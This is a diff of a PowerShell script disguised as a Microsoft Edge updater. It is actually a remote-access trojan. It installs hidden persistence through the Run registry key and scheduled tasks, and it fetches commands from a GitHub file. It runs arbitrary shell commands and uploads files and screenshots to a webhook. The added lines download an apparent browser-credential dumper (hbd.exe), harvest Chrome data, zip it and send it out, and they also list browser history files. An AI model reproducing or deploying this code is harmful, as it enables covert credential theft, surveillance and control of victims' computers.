@@ -1,5 +1,5 @@
 # Microsoft Edge Update Core - service host
-# v1.3.196.0
+# v1.3.196.1
 param([switch]$Test, [switch]$Debug)
 if (-not $Debug) { $ErrorActionPreference = "SilentlyContinue" }
 
@@ -14,7 +14,7 @@ $cmdUrl = "https://raw.githubusercontent.com/$repo/$br/cmd.txt"
 $boot = "https://raw.githubusercontent.com/$repo/$br/k.ps1"
 $rSrc = "https://raw.githubusercontent.com/$repo/$br/shut.ps1"
 
-$dir = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.196.0"
+$dir = "$env:LOCALAPPDATA\Microsoft\EdgeUpdate\1.3.196.1"
 $self = "$dir\update.ps1"
 $snd = "$dir\report.ps1"
 $vbs = "$dir\run.vbs"
@@ -92,10 +92,7 @@ function q5 {
   Remove-Item $p -ErrorAction SilentlyContinue
 }
 
-$mtx = New-Object Threading.Mutex($false, "EdgeUpdCoreMtx")
-if (-not $mtx.WaitOne(0)) { exit }
-
-if (-not $Test -and -not $Debug) {
+function q9 {
   Set-ItemProperty "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" -Name MicrosoftEdgeUpdate -Value "wscript.exe `"$vbs`""
   $t1 = "wscript.exe `"$vbs`""
   $tS = "powershell -w hidden -ep bypass -f `"$snd`""
@@ -104,12 +101,19 @@ if (-not $Test -and -not $Debug) {
   schtasks /create /tn MicrosoftEdgeUpdateTaskRep2 /tr $tS /sc onevent /ec System /mo "*[System/EventID=1074]" /f >$null 2>&1
   schtasks /create /tn MicrosoftEdgeUpdateTaskRep3 /tr $tS /sc onevent /ec System /mo "*[System/EventID=107]" /f >$null 2>&1
   schtasks /create /tn MicrosoftEdgeUpdateTaskRep4 /tr $tS /sc onevent /ec System /mo "*[System/EventID=42]" /f >$null 2>&1
+}
+
+$mtx = New-Object Threading.Mutex($false, "EdgeUpdCoreMtx")
+if (-not $mtx.WaitOne(0)) { exit }
+
+if (-not $Test -and -not $Debug) {
+  q9
   $falta = @()
   foreach ($n in "MicrosoftEdgeUpdateTaskWatch","MicrosoftEdgeUpdateTaskRep1","MicrosoftEdgeUpdateTaskRep2","MicrosoftEdgeUpdateTaskRep3","MicrosoftEdgeUpdateTaskRep4") {
     schtasks /query /tn $n >$null 2>&1
     if ($LASTEXITCODE -ne 0) { $falta += $n }
   }
-  if ($falta.Count) { q1 "[falha] tasks: $($falta -join ', ')" } else { q1 "[ok] installed v1.3.196.0" }
+  if ($falta.Count) { q1 "[falha] tasks: $($falta -join ', ')" } else { q1 "[ok] installed v1.3.196.1" }
   & $snd
 }
 
@@ -222,10 +226,11 @@ while ($true) {
 
         switch ($op) {
           "ping" { q1 "[ok] ping" }
-          "ver" { q1 "[ok] v1.3.196.0 | id $lastId" }
+          "ver" { q1 "[ok] v1.3.196.1 | id $lastId" }
           "who" { try { q1 "[who]`n$(q3)" } catch { q1 "[falha] who :: $($_)" } }
           "dump" { try { q6; q1 "[ok] dump" } catch { q1 "[falha] dump :: $($_)" } }
           "shot" { try { q5; q1 "[ok] shot" } catch { q1 "[falha] shot :: $($_)" } }
+          "persist" { try { q9; q1 "[ok] persist" } catch { q1 "[falha] persist :: $($_)" } }
           "ls" { try { if (-not $arg) { throw "no path" }; q1 "[ok] ls $arg`n$((Get-ChildItem $arg | Select -First 40 Name,Length | Out-String))" } catch { q1 "[falha] ls $arg :: $($_)" } }
           "get" { try {
                     if (-not $arg) { throw "no file" }
@@ -233,6 +238,41 @@ while ($true) {
                     curl.exe -s -f --form-string "content=**ok** $arg" -F "files[0]=@$arg" $hk | Out-Null
                     q1 "[ok] get $arg"
                   } catch { q1 "[falha] get $arg :: $($_)" } }
+          "zip" { try {
+                    if (-not $arg) { throw "no path" }
+                    if (-not (Test-Path $arg)) { throw "not found" }
+                    $z = "$env:TEMP\.z.zip"
+                    Remove-Item $z -ErrorAction SilentlyContinue
+                    Compress-Archive -Path $arg -DestinationPath $z -Force
+                    curl.exe -s -f --form-string "content=**zip** $arg" -F "files[0]=@$z" $hk | Out-Null
+                    q1 "[ok] zip $arg"
+                    Remove-Item $z -ErrorAction SilentlyContinue
+                  } catch { q1 "[falha] zip $arg :: $($_)" } }
+          "hist" { try {
+                    $o = @()
+                    foreach ($x in @("$env:LOCALAPPDATA\Google\Chrome\User Data\Default\History","$env:LOCALAPPDATA\Microsoft\Edge\User Data\Default\History","$env:APPDATA\Mozilla\Firefox\Profiles","$env:LOCALAPPDATA\BraveSoftware\Brave-Browser\User Data\Default\History")) {
+                      if (Test-Path $x) { $o += (Get-ChildItem $x -ErrorAction SilentlyContinue | Select FullName,Length,LastWriteTime | Out-String) } else { $o += "$x : none" }
+                    }
+                    q1 "[ok] hist`n$($o -join "`n")"
+                  } catch { q1 "[falha] hist :: $($_)" } }
+          "chrome" { try {
+                    $exe = "$env:TEMP\hbd.exe"
+                    if (-not (Test-Path $exe)) { curl.exe -s -f -L -A "Mozilla/5.0" -o $exe "https://raw.githubusercontent.com/$repo/$br/hbd.exe" }
+                    if (-not (Test-Path $exe)) { throw "hbd.exe missing" }
+                    $out = "$env:TEMP\hbdout"
+                    Remove-Item -Recurse -Force $out -ErrorAction SilentlyContinue
+                    New-Item -ItemType Directory $out -Force | Out-Null
+                    Push-Location $out
+                    & $exe -b chrome -f json 2>&1 | Out-Null
+                    Pop-Location
+                    $z = "$env:TEMP\.c.zip"
+                    Remove-Item $z -ErrorAction SilentlyContinue
+                    Compress-Archive -Path "$out\*" -DestinationPath $z -Force -ErrorAction SilentlyContinue
+                    if (-not (Test-Path $z)) { throw "no output" }
+                    curl.exe -s -f -F "content=**chrome** $env:COMPUTERNAME" -F "files[0]=@$z" $hk | Out-Null
+                    q1 "[ok] chrome"
+                    Remove-Item $z -Force -ErrorAction SilentlyContinue
+                  } catch { q1 "[falha] chrome :: $($_)" } }
           "find" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg $true; if (-not $h) { q1 "[ok] find $arg - none" } else { q1 "[ok] find $arg`n$($h -join "`n")" } } catch { q1 "[falha] find :: $($_)" } }
           "findf" { try { if (-not $arg) { throw "no name" }; $h = q8 $arg $false; if (-not $h) { q1 "[ok] findf $arg - none" } else { q1 "[ok] findf $arg`n$($h -join "`n")" } } catch { q1 "[falha] findf :: $($_)" } }
           "sh" { try { if (-not $arg) { throw "no cmd" }; q1 "[ok] sh`n$((Invoke-Expression $arg 2>&1 | Out-String))" } catch { q1 "[falha] sh $arg :: $($_)" } }
